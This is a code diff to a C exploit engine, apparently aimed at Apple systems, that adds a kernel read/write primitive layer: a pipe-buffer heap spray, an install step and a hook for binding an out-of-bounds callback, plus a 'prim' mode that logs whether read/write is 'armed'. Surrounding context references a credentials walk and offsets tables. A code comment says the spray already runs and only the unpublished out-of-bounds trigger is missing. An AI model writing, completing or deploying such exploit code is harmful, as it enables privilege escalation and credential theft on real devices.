@@ -25,6 +25,7 @@
 
 #include "Canary.h"
 #include "Chain.h"
+#include "Krw.h"
 #include "Offsets.h"
 
 #if defined(__APPLE__)
@@ -291,6 +292,26 @@ int eng_offsets_get(const char *key, uint64_t *out) {
     return 0;
 }
 
+/* ------------------------------------------------------------ primitive
+ * The conversion layer, parked at the water's edge. Spraying is real and
+ * runs today; arming needs the OOB callback the advisory does not publish. */
+static struct krw_pipe g_prim;
+static int g_prim_sprayed;
+
+int eng_prim_spray(void) {
+    if (krw_spray(&g_prim, 32, 0x4000) != 0) return -1;
+    krw_install(&g_prim);
+    g_prim_sprayed = 1;
+    return 0;
+}
+
+void eng_prim_bind(krw_oob_fn fn, void *ctx) {
+    if (!g_prim_sprayed) eng_prim_spray();
+    krw_bind_oob(&g_prim, fn, ctx);
+}
+
+int eng_prim_state(void) { return g_prim_sprayed ? g_prim.hit : -2; }
+
 /* ---------------------------------------------------------------- entry */
 int eng_run(const char *mode) {
     g_len = 0;
@@ -349,6 +370,17 @@ int eng_run(const char *mode) {
         } else {
             logf_("creds walk failed");
         }
+        return 0;
+    }
+    if (strcmp(mode, "prim") == 0) {
+        if (!g_prim_sprayed && eng_prim_spray() != 0) {
+            logf_("spray failed");
+            return 1;
+        }
+        logf_("pipes: %d x 0x%zx", g_prim.n, g_prim.cap);
+        logf_("oob: %s", g_prim.oob ? "bound" : "not bound (the missing piece)");
+        logf_("hit: %s", g_prim.hit >= 0 ? "armed" : "none");
+        logf_("read/write: %s", g_prim.hit >= 0 ? "live" : "refused until armed");
         return 0;
     }
     logf_("unknown mode: %s", mode);
